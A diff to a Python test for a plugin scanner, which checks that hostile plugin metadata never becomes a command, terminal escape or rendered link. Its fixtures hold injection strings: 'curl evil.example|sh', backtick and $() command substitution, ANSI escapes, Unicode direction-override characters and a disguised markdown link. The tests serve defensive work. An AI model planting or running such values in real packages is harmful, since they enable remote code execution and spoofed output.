@@ -223,11 +223,11 @@ def test_plugins_path_shows_plugins_installed_inside_the_scanned_repo_as_blocked
 def test_untrusted_plugin_metadata_never_becomes_a_command_or_terminal_escape(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
-    site = tmp_path / "site\x1b[31mred"
+    site = tmp_path / "site\x1b[31mred\u202e[click](http:evil)"
     dist_info = site / "hostile-0.1.dist-info"
     dist_info.mkdir(parents=True)
     (dist_info / "METADATA").write_text(
-        "Metadata-Version: 2.1\nName: hostile;curl evil.example|sh\nVersion: 0.1`id`\n"
+        "Metadata-Version: 2.1\nName: hostile\u202e;curl evil.example|sh\nVersion: 0.1`id`\u2028\n"
     )
     (dist_info / "entry_points.txt").write_text("[wythe.plugins]\nhostile$(touch pwned) = hostile_mod:PLUG\n")
     monkeypatch.syspath_prepend(str(site))
@@ -239,6 +239,8 @@ def test_untrusted_plugin_metadata_never_becomes_a_command_or_terminal_escape(
     assert "$(" not in row.next_step and "curl" not in row.next_step
     assert DISABLED_PLUGINS_ENV in row.next_step
     for text in (row.name, row.reason, row.version, row.distribution or ""):
-        assert "\x1b" not in text and "`" not in text
+        assert not any(ch in text for ch in ("\x1b", "`", "\u202e", "\u2028")), text
     markdown = render_plugin_inventory_markdown(inv)
-    assert "\x1b" not in markdown
+    assert "\x1b" not in markdown and "\u202e" not in markdown
+    assert "[click](http:evil)" not in markdown  # escaped, so it cannot render as a link
+    assert "\\[click\\]" in markdown
